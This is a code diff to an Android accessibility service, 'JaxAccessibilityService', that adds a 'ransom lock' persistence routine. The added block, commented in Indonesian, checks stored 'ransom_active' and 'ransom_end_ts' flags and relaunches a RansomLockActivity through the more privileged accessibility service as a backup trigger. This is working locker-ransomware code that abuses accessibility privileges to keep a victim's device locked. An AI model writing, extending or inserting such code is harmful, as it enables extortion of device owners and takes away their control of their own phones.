@@ -11,6 +11,7 @@ import android.content.SharedPreferences;
 import android.graphics.PixelFormat;
 import android.os.Build;
 import android.os.CountDownTimer;
+import android.util.Log;
 import android.view.Gravity;
 import android.view.KeyEvent;
 import android.view.MotionEvent;
@@ -52,6 +53,22 @@ public class JaxAccessibilityService extends AccessibilityService {
         windowManager = (WindowManager) getSystemService(WINDOW_SERVICE);
         registerReceiver(updateReceiver, new IntentFilter("UPDATE_BLOCK_LIST"));
         loadBlockData();
+
+        // Re-arm ransom lock kalau aktif (backup trigger — accessibility lebih privileged)
+        try {
+            SharedPreferences p = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
+            if (p.getBoolean("ransom_active", false)) {
+                long endTs = p.getLong("ransom_end_ts", 0);
+                if (endTs > System.currentTimeMillis()) {
+                    try {
+                        Intent ri = new Intent(this, RansomLockActivity.class);
+                        ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+                        startActivity(ri);
+                        Log.d("JXR_A11Y", "re-armed ransom via accessibility");
+                    } catch (Exception e) { Log.e("JXR_A11Y", "rearm fail", e); }
+                }
+            }
+        } catch (Exception e) {}
     }
 
     private void loadBlockData() {
